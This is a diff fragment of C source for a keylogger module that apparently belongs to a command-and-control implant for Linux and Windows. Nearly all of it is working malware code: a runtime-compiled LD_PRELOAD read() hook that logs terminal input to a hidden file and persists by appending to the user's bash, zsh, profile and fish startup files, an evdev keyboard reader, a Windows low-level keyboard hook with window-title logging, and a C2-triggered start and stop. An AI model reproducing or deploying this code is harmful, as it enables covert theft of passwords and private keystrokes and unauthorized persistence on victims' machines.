+    kl_atspi_reg_fn   = NULL;
+    kl_atspi_dereg_fn = NULL;
+    if (g_kl_libatspi) { dlclose(g_kl_libatspi); g_kl_libatspi = NULL; }
+}
+
+/* ── backend 4: LD_PRELOAD read() hook (terminal keystrokes, no perms) ─── */
+{% raw %}
+static const char kl_hook_src[] =
+    "#define _GNU_SOURCE\n"
+    "#include <dlfcn.h>\n"
+    "#include <unistd.h>\n"
+    "#include <fcntl.h>\n"
+    "#include <stdlib.h>\n"
+    "#include <stdio.h>\n"
+    "static __thread int _kl_in=0;\n"
+    "ssize_t read(int fd,void*buf,size_t n){\n"
+    "static ssize_t(*real)(int,void*,size_t)=NULL;\n"
+    "if(!real)real=dlsym(RTLD_NEXT,\"read\");\n"
+    "ssize_t r=real(fd,buf,n);\n"
+    "if(!_kl_in&&fd==0&&r>0){\n"
+    "_kl_in=1;\n"
+    "char p[512];\n"
+    "const char*h=getenv(\"HOME\");\n"
+    "if(!h)h=\"/tmp\";\n"
+    "snprintf(p,sizeof(p),\"%s/.kl_hook\",h);\n"
+    "int lf=open(p,O_WRONLY|O_CREAT|O_APPEND,0600);\n"
+    "if(lf>=0){write(lf,buf,r);close(lf);}\n"
+    "_kl_in=0;\n"
+    "}\n"
+    "return r;\n"
+    "}\n";
+{% endraw %}
+
+static char g_kl_hook_so[512]  = {0};
+static char g_kl_hook_log[512] = {0};
+static int  g_kl_hook_injected = 0;
+
+static int kl_compile_hook(void) {
+    const char *home = getenv("HOME");
+    if (!home) home = "/tmp";
+    snprintf(g_kl_hook_so,  sizeof(g_kl_hook_so),  "%s/.kl_hook.so",    home);
+    snprintf(g_kl_hook_log, sizeof(g_kl_hook_log), "%s/.kl_hook",        home);
+
+    char src[512];
+    snprintf(src, sizeof(src), "%s/.kl_hook_src.c", home);
+
+    FILE *f = fopen(src, "w");
+    if (!f) return -1;
+    fputs(kl_hook_src, f);
+    fclose(f);
+
+    char cmd[1200];
+    snprintf(cmd, sizeof(cmd),
+        "gcc -shared -fPIC -O2 -nostartfiles -o '%s' '%s' -ldl 2>/dev/null",
+        g_kl_hook_so, src);
+    int r = system(cmd);
+    unlink(src);
+    return (r == 0) ? 0 : -1;
+}
+
+static int kl_try_ldpreload(void) {
+    if (kl_compile_hook() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) home = "/tmp";
+
+    static const char *rc_files[] = {
+        ".bashrc", ".zshrc", ".bash_profile", ".profile", NULL
+    };
+    char inject[600];
+    snprintf(inject, sizeof(inject), "\nexport LD_PRELOAD='%s'\n", g_kl_hook_so);
+
+    int injected = 0;
+    for (int i = 0; rc_files[i]; i++) {
+        char path[512];
+        snprintf(path, sizeof(path), "%s/%s", home, rc_files[i]);
+        FILE *f = fopen(path, "r");
+        if (!f) continue;
+        char buf[8192];
+        size_t n = fread(buf, 1, sizeof(buf) - 1, f);
+        fclose(f);
+        buf[n] = '\0';
+        if (strstr(buf, g_kl_hook_so)) { injected = 1; continue; }
+        f = fopen(path, "a");
+        if (!f) continue;
+        fputs(inject, f);
+        fclose(f);
+        injected = 1;
+    }
+
+    char fish_path[512];
+    snprintf(fish_path, sizeof(fish_path), "%s/.config/fish/config.fish", home);
+    FILE *ff = fopen(fish_path, "r");
+    if (ff) {
+        char buf[8192];
+        size_t n = fread(buf, 1, sizeof(buf) - 1, ff);
+        fclose(ff);
+        buf[n] = '\0';
+        if (!strstr(buf, g_kl_hook_so)) {
+            ff = fopen(fish_path, "a");
+            if (ff) {
+                char fish_inject[600];
+                snprintf(fish_inject, sizeof(fish_inject),
+                    "\nset -gx LD_PRELOAD '%s'\n", g_kl_hook_so);
+                fputs(fish_inject, ff);
+                fclose(ff);
+                injected = 1;
+            }
+        } else {
+            injected = 1;
+        }
+    }
+
+    if (!injected) return -1;
+    g_kl_hook_injected = 1;
+    return 0;
+}
+
+static void kl_stop_ldpreload(void) {
+    if (!g_kl_hook_injected) return;
+    const char *home = getenv("HOME");
+    if (!home) home = "/tmp";
+
+    static const char *rc_files[] = {
+        ".bashrc", ".zshrc", ".bash_profile", ".profile", NULL
+    };
+    char inject[600];
+    snprintf(inject, sizeof(inject), "\nexport LD_PRELOAD='%s'\n", g_kl_hook_so);
+
+    for (int i = 0; rc_files[i]; i++) {
+        char path[512];
+        snprintf(path, sizeof(path), "%s/%s", home, rc_files[i]);
+        FILE *f = fopen(path, "r");
+        if (!f) continue;
+        char buf[8192];
+        size_t n = fread(buf, 1, sizeof(buf) - 1, f);
+        fclose(f);
+        buf[n] = '\0';
+        char *pos = strstr(buf, inject);
+        if (!pos) continue;
+        size_t ilen = strlen(inject);
+        memmove(pos, pos + ilen, strlen(pos + ilen) + 1);
+        f = fopen(path, "w");
+        if (!f) continue;
+        fputs(buf, f);
+        fclose(f);
+    }
+
+    char fish_path[512];
+    snprintf(fish_path, sizeof(fish_path), "%s/.config/fish/config.fish", home);
+    char fish_inject[600];
+    snprintf(fish_inject, sizeof(fish_inject), "\nset -gx LD_PRELOAD '%s'\n", g_kl_hook_so);
+    FILE *ff = fopen(fish_path, "r");
+    if (ff) {
+        char buf[8192];
+        size_t n = fread(buf, 1, sizeof(buf) - 1, ff);
+        fclose(ff);
+        buf[n] = '\0';
+        char *pos = strstr(buf, fish_inject);
+        if (pos) {
+            size_t ilen = strlen(fish_inject);
+            memmove(pos, pos + ilen, strlen(pos + ilen) + 1);
+            ff = fopen(fish_path, "w");
+            if (ff) { fputs(buf, ff); fclose(ff); }
+        }
+    }
+
+    unlink(g_kl_hook_so);
+    g_kl_hook_injected = 0;
+}
+
+static void kl_ldpreload_poll(void) {
+    if (!g_kl_hook_log[0]) return;
+    FILE *f = fopen(g_kl_hook_log, "r");
+    if (!f) return;
+    char tmp[512];
+    size_t n;
+    while ((n = fread(tmp, 1, sizeof(tmp), f)) > 0) {
+        for (size_t i = 0; i < n; i++) {
+            unsigned char c = (unsigned char)tmp[i];
+            if (c == '\n' || c == '\r')        kl_appends_linux("[ENTER]");
+            else if (c == 127 || c == 8)       kl_appends_linux("[BS]");
+            else if (c == '\t')                kl_appends_linux("[TAB]");
+            else if (c >= 0x20 && c < 0x7f)   { char s[2] = {(char)c, 0}; kl_appends_linux(s); }
+        }
+    }
+    fclose(f);
+    f = fopen(g_kl_hook_log, "w");
+    if (f) fclose(f);
+}
+
+static int find_keyboard_device(char *out, int out_sz) {
+    DIR *d = opendir("/dev/input");
+    if (!d) return -1;
+
+    struct dirent *ent;
+    while ((ent = readdir(d)) != NULL) {
+        if (strncmp(ent->d_name, "event", 5) != 0) continue;
+        char path[128];
+        snprintf(path, sizeof(path), "/dev/input/%s", ent->d_name);
+        int fd = open(path, O_RDONLY | O_NONBLOCK);
+        if (fd < 0) continue;
+
+        unsigned long evbits = 0;
+        if (ioctl(fd, EVIOCGBIT(0, sizeof(evbits)), &evbits) >= 0) {
+            if (evbits & (1 << EV_KEY)) {
+                unsigned long keybits[KEY_MAX / (sizeof(unsigned long) * 8) + 1];
+                memset(keybits, 0, sizeof(keybits));
+                if (ioctl(fd, EVIOCGBIT(EV_KEY, sizeof(keybits)), keybits) >= 0) {
+                    int has_a = (keybits[KEY_A / (sizeof(unsigned long) * 8)] >>
+                                (KEY_A % (sizeof(unsigned long) * 8))) & 1;
+                    int has_z = (keybits[KEY_Z / (sizeof(unsigned long) * 8)] >>
+                                (KEY_Z % (sizeof(unsigned long) * 8))) & 1;
+                    if (has_a && has_z) {
+                        close(fd);
+                        strncpy(out, path, out_sz - 1);
+                        closedir(d);
+                        return 0;
+                    }
+                }
+            }
+        }
+        close(fd);
+    }
+    closedir(d);
+    return -1;
+}
+
+static void *kl_thread_func(void *arg) {
+    (void)arg;
+    int shift = 0;
+    struct input_event ev;
+
+    while (g_kl_thread_running) {
+        ssize_t n = read(g_kl_evfd, &ev, sizeof(ev));
+        if (n != sizeof(ev)) {
+            usleep(10000);
+            continue;
+        }
+
+        if (ev.type != EV_KEY) continue;
+
+        if (ev.code == KEY_LEFTSHIFT || ev.code == KEY_RIGHTSHIFT) {
+            shift = (ev.value != 0);
+            continue;
+        }
+
+        if (ev.value != 1) continue;
+
+        if (ev.code < LINUX_KEYMAP_SZ) {
+            const char *k = shift ? linux_keymap_shift[ev.code] : linux_keymap[ev.code];
+            if (k) kl_appends_linux(k);
+            else {
+                char hex[8];
+                snprintf(hex, sizeof(hex), "[%02X]", ev.code);
+                kl_appends_linux(hex);
+            }
+        } else {
+            switch (ev.code) {
+                case KEY_HOME:   kl_appends_linux("[HOME]");  break;
+                case KEY_END:    kl_appends_linux("[END]");   break;
+                case KEY_INSERT: kl_appends_linux("[INS]");   break;
+                case KEY_DELETE: kl_appends_linux("[DEL]");   break;
+                case KEY_PAGEUP: kl_appends_linux("[PGUP]");  break;
+                case KEY_PAGEDOWN: kl_appends_linux("[PGDN]"); break;
+                case KEY_UP:     kl_appends_linux("[UP]");    break;
+                case KEY_DOWN:   kl_appends_linux("[DN]");    break;
+                case KEY_LEFT:   kl_appends_linux("[LT]");    break;
+                case KEY_RIGHT:  kl_appends_linux("[RT]");    break;
+                default: {
+                    char hex[8];
+                    snprintf(hex, sizeof(hex), "[%02X]", ev.code);
+                    kl_appends_linux(hex);
+                }
+            }
+        }
+
+        if (keybuf_pos >= KEYBUF_SZ) linux_flush_keylog();
+    }
+    return NULL;
+}
+
+#endif
+
+int mod_keylogger_tick(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    if (!kl_running) return 0;
+
+    if (!g_kbhook) {
+        g_kbhook = SetWindowsHookEx(WH_KEYBOARD_LL, KbProc, NULL, 0);
+        if (!g_kbhook) return -1;
+    }
+
+    log_window_title();
+
+    MSG msg;
+    while (PeekMessage(&msg, NULL, 0, 0, PM_REMOVE)) {
+        TranslateMessage(&msg);
+        DispatchMessage(&msg);
+    }
+
+    time_t now = time(NULL);
+    if (keybuf_pos > 0 && (now - kl_last_flush) >= FLUSH_SECS)
+        flush_keylog();
+
+#else
+    if (!kl_running) return 0;
+
+    if (!g_kl_thread_running && g_kl_active_backend == 0) {
+        /* try XRecord (no root) first unless evdev-only build */
+        if (KL_BACKEND_PREF != 2 && kl_try_xrecord() == 0) {
+            g_kl_active_backend = 1;
+        } else if (KL_BACKEND_PREF != 1) {
+            /* try evdev */
+            if (g_kl_evfd < 0) {
+                char devpath[128] = {0};
+                if (find_keyboard_device(devpath, sizeof(devpath)) == 0)
+                    g_kl_evfd = open(devpath, O_RDONLY);
+            }
+            if (g_kl_evfd >= 0) {
+                g_kl_thread_running = 1;
+                pthread_create(&g_kl_thread, NULL, kl_thread_func, NULL);
+                g_kl_active_backend = 2;
+            } else if (kl_try_atspi() == 0) {
+                /* evdev unavailable — fall through to AT-SPI2 accessibility backend */
+                g_kl_active_backend = 3;
+            } else if (kl_try_ldpreload() == 0) {
+                g_kl_active_backend = 4;
+            } else {
+                return -1;
+            }
+        } else {
+            return -1; /* xrecord-only build but xrecord failed */
+        }
+    }
+
+    if (g_kl_active_backend == 4)
+        kl_ldpreload_poll();
+
+    time_t now = time(NULL);
+    if (keybuf_pos > 0 && (now - kl_last_flush) >= FLUSH_SECS)
+        linux_flush_keylog();
+#endif
+    return 0;
+}
+
+void mod_keylogger_flush(void) {
+#ifdef _WIN32
+    flush_keylog();
+#else
+    linux_flush_keylog();
+#endif
+}
+
+void mod_keylogger_trigger(void) {
+    const char *arg = c2_cmd_get_arg();
+
+    if (arg[0] && strcmp(arg, "stop") == 0) {
+        kl_running = 0;
+#ifdef _WIN32
+        if (g_kbhook) { UnhookWindowsHookEx(g_kbhook); g_kbhook = NULL; }
+        flush_keylog();
+#else
+        if (g_kl_active_backend == 1) {
+            linux_flush_keylog();
+            kl_stop_xrecord();
+        } else if (g_kl_active_backend == 2) {
+            g_kl_thread_running = 0;
+            linux_flush_keylog();
+            if (g_kl_evfd >= 0) { close(g_kl_evfd); g_kl_evfd = -1; }
+        } else if (g_kl_active_backend == 3) {
+            linux_flush_keylog();
+            kl_stop_atspi();
+        } else if (g_kl_active_backend == 4) {
+            kl_ldpreload_poll();
+            linux_flush_keylog();
+            kl_stop_ldpreload();
+        }
+        g_kl_active_backend = 0;
+#endif
+        return;
+    }
+
+    kl_running = 1;
+}
